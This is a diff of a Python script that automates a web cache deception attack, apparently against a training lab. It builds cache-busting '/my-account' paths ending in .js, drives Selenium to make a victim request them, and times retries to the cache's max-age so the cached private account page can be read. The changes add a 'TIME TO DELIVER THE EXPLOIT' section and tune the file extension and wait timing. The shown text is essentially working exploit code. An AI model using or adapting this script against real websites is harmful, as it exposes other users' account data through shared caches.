@@ -356,13 +356,17 @@ print_cache_exposure(url_with_extension, response)
 
 time.sleep(2)
 
+############################
+# TIME TO DELIVER THE EXPLOIT
+############################
+
 cache_status = response.headers.get("X-Cache", "").strip()
 cache_max_age = get_max_age(response)
 for i in range(0, 30):
     if cache_status.casefold().startswith("hit") and cache_max_age is not None:
         # generate a new uuid for the next request to avoid hitting the cache again
         uuid = str(int(time.time() * 1000))
-        caching_path = "/my-account" + "/carlito" + uuid + ".css"
+        caching_path = "/my-account" + "/carlito" + uuid + ".js"
         page_to_be_cached = base_url + caching_path
         print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
         if(start_selenium(lab_id, page_to_be_cached) == 1):
@@ -371,7 +375,7 @@ for i in range(0, 30):
                 "Successfully completed the exploit delivery.",
             )
 
-            time_to_wait = cache_max_age + i
+            time_to_wait = cache_max_age - 10 + i
 
             print_step(
                 "WAITING FOR CACHE EXPOSURE",
@@ -407,7 +411,7 @@ for i in range(0, 30):
                 "SELENIUM AUTOMATION",
                 "Failed to complete.",
             )
-            
+
     print_step("RETRYING WITHIN CACHE LIFETIME with i=" + str(i), f"GET {url_with_extension} to check if the cache is still valid.")
     time.sleep(5)
 
